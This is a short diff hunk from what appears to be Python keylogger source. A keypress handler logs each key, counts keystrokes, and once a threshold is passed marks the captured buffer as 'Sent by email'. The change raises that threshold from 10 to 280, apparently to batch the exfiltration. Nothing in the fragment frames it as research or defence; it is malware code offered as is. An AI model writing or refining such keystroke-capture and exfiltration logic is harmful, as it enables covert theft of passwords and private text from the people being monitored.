@@ -36,7 +36,7 @@ def on_press(key):
     logger.info(keys)
 
     print(f"COUNT: {count}")
-    if count > 10:
+    if count > 280:
         logger.info('Sent by email')
         logger.info('DONE')
         log_content = log_buffer.getvalue()
